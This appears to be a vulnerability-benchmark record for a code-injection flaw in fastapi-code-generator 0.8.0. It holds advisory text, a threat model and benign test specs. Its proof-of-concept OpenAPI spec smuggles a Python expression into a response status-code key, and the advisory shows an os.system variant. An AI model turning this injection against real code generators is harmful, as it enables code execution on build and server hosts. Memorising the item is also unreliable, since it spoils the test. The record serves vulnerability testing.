@@ -1,0 +1,673 @@
+{
+ "id": "GHSA-6xmv-cjr5-w3q8",
+ "ecosystem": "PyPI",
+ "package": "fastapi-code-generator",
+ "module": "fastapi_code_generator.cli",
+ "vulnerable_version": "0.8.0",
+ "fixed_version": "0.8.1",
+ "cwe": "CWE-94",
+ "vuln_class": "code_injection",
+ "published": "2026-11-09T19:46:27Z",
+ "advisory": "fastapi-code-generator: Import-time RCE via response status-code key -> unescaped @app.get(..., responses={...}) dict\n\n### Summary\n\nfastapi-code-generator (koxudaxi) emits an operation's extra responses into the route decorator's responses={...} dict, using each response's status-code key as a single-quoted string literal without escaping the '. A ' in a status-code key closes the dict-key string and, via concatenation, injects a live expression that the decorator argument evaluates when main.py is imported (the ASGI server imports it at startup) -- code execution, no request. The status-code key is a pure data field. Verified on\nfastapi-code-generator 0.8.0 / Python 3 / FastAPI.\n\n### Details\n\n```python\n@app.get(\n '/u', response_model=None,\n responses={\n '404' + (__import__(\"os\").system('…') or \"\") + 'x': {'model': Thing}\n },\n)\ndef get_thing() -> None:\n pass\n```\n\nThe responses={...} dict is emitted only when the operation has a second (non-primary) response, so the malicious key is any additional response status. The generator post-processes with black/isort, so a syntax-breaking payload aborts generation (DoS); a valid-Python concat ('+expr+', kept valid with (... or \"\")) is written and runs at import. The response content-type key is NOT a sink (normalized to 'model'). info.* are repr-escaped; operationId -> function_name fails closed (DoS-resistant).\n\nNot a duplicate: same product as the path -> @app.get('…') and summary -> handler-docstring findings, but a different field (response status-code key) and position (the responses={...} decorator dict key). Distinct from OpenAPI Generator's python-fastapi. Models come from datamodel-code-generator (repr-escaped).\n\n### PoC\n\n`reproduce.sh` (+ `make_spec.py`) attached: generates the app and merely imports main.py; the injected expression runs at decorator evaluation and writes a marker. Verified on 0.8.0.\n\n### Impact\n\nCode execution at import/startup in any application/CI that generates a FastAPI app with\nfastapi-code-generator from an attacker-controlled or attacker-influenced spec (multi-response operation)\nand imports/serves it. Estimated Critical, e.g. `CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N`.",
+ "threat_model": "A scaffolding tool or CI job turns an OpenAPI spec into a FastAPI app with fastapi-code-generator and then imports the generated module to serve or smoke-test it (as an ASGI server does at startup). The attacker controls only the OpenAPI spec document -- in particular an operation's extra (non-primary) response status-code key, a pure data field. On 0.8.0 that key is written into the generated route decorator's responses={...} dict as an unescaped single-quoted string literal, so a key containing a quote injects a live Python expression that executes the moment the generated main.py is imported -- remote code execution with no HTTP request. 0.8.1 escapes the status-code keys.",
+ "harness": "harness.py",
+ "oracle": {
+  "type": "code_injection"
+ },
+ "poc": {
+  "entry": "generate_and_import",
+  "args": [
+   {
+    "openapi": "3.0.0",
+    "info": {
+     "title": "Svc",
+     "version": "1.0.0"
+    },
+    "paths": {
+     "/thing": {
+      "get": {
+       "operationId": "get_thing",
+       "responses": {
+        "200": {
+         "description": "ok",
+         "content": {
+          "application/json": {
+           "schema": {
+            "$ref": "#/components/schemas/Ok"
+           }
+          }
+         }
+        },
+        "404' + (open(\"PWNED\",\"w\").close() or \"\") + 'x": {
+         "description": "extra",
+         "content": {
+          "application/json": {
+           "schema": {
+            "$ref": "#/components/schemas/Extra"
+           }
+          }
+         }
+        }
+       }
+      }
+     }
+    },
+    "components": {
+     "schemas": {
+      "Ok": {
+       "type": "object",
+       "properties": {
+        "a": {
+         "type": "string"
+        }
+       }
+      },
+      "Extra": {
+       "type": "object",
+       "properties": {
+        "b": {
+         "type": "integer"
+        }
+       }
+      }
+     }
+    }
+   }
+  ]
+ },
+ "benign": [
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/items": {
+       "get": {
+        "operationId": "list_items",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/thing": {
+       "get": {
+        "operationId": "get_thing",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "404": {
+          "description": "missing",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/thing": {
+       "get": {
+        "operationId": "get_thing",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "404": {
+          "description": "missing",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         },
+         "500": {
+          "description": "err",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Err"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       },
+       "Err": {
+        "type": "object",
+        "properties": {
+         "c": {
+          "type": "boolean"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/users/{user_id}": {
+       "get": {
+        "operationId": "get_user",
+        "parameters": [
+         {
+          "name": "user_id",
+          "in": "path",
+          "required": true,
+          "schema": {
+           "type": "integer"
+          }
+         }
+        ],
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/a": {
+       "get": {
+        "operationId": "get_a",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         }
+        }
+       }
+      },
+      "/b": {
+       "post": {
+        "operationId": "make_b",
+        "responses": {
+         "201": {
+          "description": "made",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "400": {
+          "description": "bad",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_only",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/thing": {
+       "get": {
+        "operationId": "get_thing",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "404": {
+          "description": "missing",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_routers_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/widget": {
+       "get": {
+        "operationId": "get_widget",
+        "tags": [
+         "web"
+        ],
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "404": {
+          "description": "missing",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  }
+ ],
+ "benign_hidden": [
+  {
+   "entry": "generate_only",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/items": {
+       "get": {
+        "operationId": "list_items",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_and_import",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/ping": {
+       "get": {
+        "operationId": "ping",
+        "responses": {
+         "200": {
+          "description": "pong",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  },
+  {
+   "entry": "generate_only",
+   "args": [
+    {
+     "openapi": "3.0.0",
+     "info": {
+      "title": "Svc",
+      "version": "1.0.0"
+     },
+     "paths": {
+      "/thing": {
+       "get": {
+        "operationId": "get_thing",
+        "responses": {
+         "200": {
+          "description": "ok",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Ok"
+            }
+           }
+          }
+         },
+         "404' + (open(\"PWNED\",\"w\").close() or \"\") + 'x": {
+          "description": "extra",
+          "content": {
+           "application/json": {
+            "schema": {
+             "$ref": "#/components/schemas/Extra"
+            }
+           }
+          }
+         }
+        }
+       }
+      }
+     },
+     "components": {
+      "schemas": {
+       "Ok": {
+        "type": "object",
+        "properties": {
+         "a": {
+          "type": "string"
+         }
+        }
+       },
+       "Extra": {
+        "type": "object",
+        "properties": {
+         "b": {
+          "type": "integer"
+         }
+        }
+       }
+      }
+     }
+    }
+   ]
+  }
+ ],
+ "entries_doc": {
+  "generate_and_import": "app = scaffold(spec); import app.main  -- runs fastapi-code-generator on the attacker-supplied OpenAPI spec (arg0, dict/JSON) and imports the generated main.py, exactly as an ASGI server does at startup. VULNERABLE SINK: an operation with a second (non-primary) response whose status-code key contains a Python expression (e.g. \"404' + (<expr> or \\\"\\\") + 'x\") is evaluated at import time because the key is emitted unescaped into the responses={...} decorator dict.",
+  "generate_only": "Same generation step but WITHOUT importing the result (generation-only build). arg0 = OpenAPI spec. Baseline usage: writing files never evaluates the decorator dict, so the payload does not run on this path.",
+  "generate_routers_and_import": "Modular variant (--generate-routers): the responses={...} dict is emitted into routers/<tag>.py and reached by importing the app. arg0 = OpenAPI spec; the same status-code-key sink applies to a tagged operation."
+ }
+}
